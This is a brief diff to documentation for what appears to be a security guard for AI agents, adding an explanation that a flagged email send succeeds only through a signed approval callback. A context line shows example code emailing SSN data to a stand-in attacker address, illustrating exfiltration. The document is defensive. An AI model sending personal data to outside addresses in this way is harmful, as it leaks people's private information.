@@ -206,6 +206,9 @@ console.log(await secured.sendEmail({ to: 'attacker@evil.example', body: '{"ssn"
 destroy();
 ```
 
+The trifecta send prints `sent` only because the signed approval callback
+releases the hold. Without that callback, protect denies the same call.
+
 ## Runtime limits for the gateway, Python SDK, and MCP proxy
 
 The gateway, Python SDK, and MCP proxy should pass the same principal and
